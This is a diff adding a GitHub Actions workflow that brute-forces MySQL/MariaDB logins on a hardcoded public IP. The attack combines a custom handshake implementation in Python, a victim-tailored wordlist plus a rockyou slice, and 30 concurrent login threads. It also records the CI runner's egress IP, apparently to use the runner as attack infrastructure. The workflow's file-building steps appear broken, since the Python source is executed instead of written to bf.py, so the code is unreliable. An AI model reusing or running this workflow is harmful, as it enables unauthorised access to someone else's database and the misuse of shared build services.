@@ -1,0 +1,162 @@
+name: mariabrute
+on:
+  workflow_dispatch:
+    inputs:
+      users:
+        description: users csv
+        required: true
+        default: 'admin,root,admin9l2'
+      offset:
+        description: wordlist offset
+        required: true
+        default: '0'
+      count:
+        description: how many words
+        required: true
+        default: '15000'
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: run
+        env:
+          BFTARGET: '51.210.18.116'
+          BFPORT: '3306'
+          BFUSERS: ${{ inputs.users }}
+          BFOFF: ${{ inputs.offset }}
+          BFCOUNT: ${{ inputs.count }}
+        run: |
+          set -u
+          echo "EGRESS=$(curl -s --max-time 10 https://ifconfig.me/ip)"
+          mkdir -p w
+          cd w
+          python3 - <<'PYEOF' > bf.py
+          import os,socket,struct,hashlib,time,json,concurrent.futures as cf
+          HOST=os.environ.get('BFTARGET','51.210.18.116'); PORT=int(os.environ.get('BFPORT','3306'))
+          USERS=os.environ.get('BFUSERS','admin').split(',')
+          OFF=int(os.environ.get('BFOFF','0')); COUNT=int(os.environ.get('BFCOUNT','15000'))
+          THREADS=30
+          def rd(s):
+              h=b''
+              while len(h)<4:
+                  c=s.recv(4-len(h))
+                  if not c: return None,None
+                  h+=c
+              ln=h[0]|(h[1]<<8)|(h[2]<<16); b=b''
+              while len(b)<ln:
+                  c=s.recv(ln-len(b))
+                  if not c: break
+                  b+=c
+              return h[3],b
+          def wr(s,seq,body):
+              ln=len(body); s.sendall(bytes([ln&255,(ln>>8)&255,(ln>>16)&255,seq&255])+body)
+          def sc(pw,salt):
+              if not pw: return b''
+              p1=hashlib.sha1(pw).digest(); p2=hashlib.sha1(p1).digest(); p3=hashlib.sha1(salt+p2).digest()
+              return bytes(a^b for a,b in zip(p1,p3))
+          def login(u,pw):
+              if isinstance(pw,str): pw=pw.encode('utf-8','ignore')
+              s=socket.socket(); s.settimeout(8)
+              try: s.connect((HOST,PORT))
+              except Exception as e: return ('CONNERR',)
+              try:
+                  seq,g=rd(s)
+                  if g is None: s.close(); return ('NONE',)
+                  i=1; j=g.index(b'\x00',i); i=j+1; i+=4
+                  s1=g[i:i+8]; i+=8; i+=1
+                  caps=g[i]|(g[i+1]<<8); i+=2; i+=1; i+=2
+                  caps|=g[i]<<16; i+=1; al=g[i]; i+=1; i+=10
+                  s2=g[i:i+max(13,al-8)]; salt=(s1+s2).rstrip(b'\x00')[:20]
+                  tok=sc(pw,salt)
+                  cc=0x1|0x4|0x200|0x2000|0x8000|0x80000|0x20000
+                  body=struct.pack('<I',cc)+struct.pack('<I',16777216)+b'\x21'+b'\x00'*23+u.encode()+b'\x00'+bytes([len(tok)])+tok+b'mysql_native_password\x00'
+                  wr(s,1,body); _,b=rd(s); s.close()
+                  if b is None: return ('NORESP',)
+                  if b[0]==0x00: return ('OK',u,pw.decode('latin1'))
+                  if b[0]==0xff:
+                      code=struct.unpack('<H',b[1:3])[0]; msg=b[9:].decode('utf-8','replace') if len(b)>9 else ''
+                      return ('ERR',code,msg)
+                  return ('OTHER',b[:30].hex())
+              except Exception as e:
+                  try: s.close()
+                  except: pass
+                  return ('EXC',str(e)[:40])
+          PYEOF
+          # build wordlist: get rockyou from a public raw mirror, plus operator mangling
+          cat > wl.txt <<'EOF'
+          S93240PERN
+          s93240pern
+          etienne2003
+          Etienne2003
+          etienne
+          Etienne
+          gecibume
+          38grnm1z
+          93240
+          Limonest
+          ic0nic
+          Ic0nic
+          subsonic
+          Subsonic
+          nobilis
+          Nobilis
+          nobilis-france
+          seohost
+          Seohost
+          h20
+          H20
+          admin
+          Admin
+          admin9l2
+          admin9l
+          password
+          Password
+          P@ssw0rd
+          wordpress
+          root
+          root123
+          admin123
+          Admin123
+          Admin@123
+          mysql
+          mysql123
+          mariadb
+          changeme
+          letmein
+          welcome
+          Welcome1
+          qwerty
+          azerty
+          123456
+          12345678
+          123456789
+          1234567890
+          EOF
+          # append rockyou slice from upstream (github rockyou mirror exists)
+          curl -s --max-time 60 -L https://raw.githubusercontent.com/brannondorsey/naive-hashcat/master/rockyou.txt -o rockyou.txt 2>/dev/null || true
+          if [ -s rockyou.txt ]; then
+            echo "rockyou lines: $(wc -l < rockyou.txt)"
+            sed -n "$((BFOFF+1)),$((BFOFF+BFCOUNT))p" rockyou.txt >> wl.txt
+          else
+            echo "no rockyou fetched; using mangling only"
+          fi
+          sort -u wl.txt -o wl.txt
+          echo "WL=$(wc -l < wl.txt)"
+          python3 - <<'PYEOF' >> bf.py
+          import os
+          wl=[l.rstrip(b'\r\n') for l in open('wl.txt','rb')]
+          wl=[x for x in wl if x]
+          tasks=[(u,p) for u in USERS for p in wl]
+          print("tasks",len(tasks),flush=True)
+          t0=time.time(); hits=[]
+          with cf.ThreadPoolExecutor(max_workers=THREADS) as ex:
+              def w(a): return (a[0],a[1],login(a[0],a[1]))
+              for u,pw,r in ex.map(w,tasks,chunksize=1):
+                  if r[0]=='OK':
+                      hits.append({'user':u,'password':pw.decode('latin1')}); print("HIT",hits[-1],flush=True)
+                  elif r[0] not in ('ERR','CONNERR'): pass
+          print("DONE hits=%s"%json.dumps(hits),flush=True)
+          PYEOF
+          python3 bf.py
+          echo "EGRESS_END=$(curl -s --max-time 10 https://ifconfig.me/ip)"
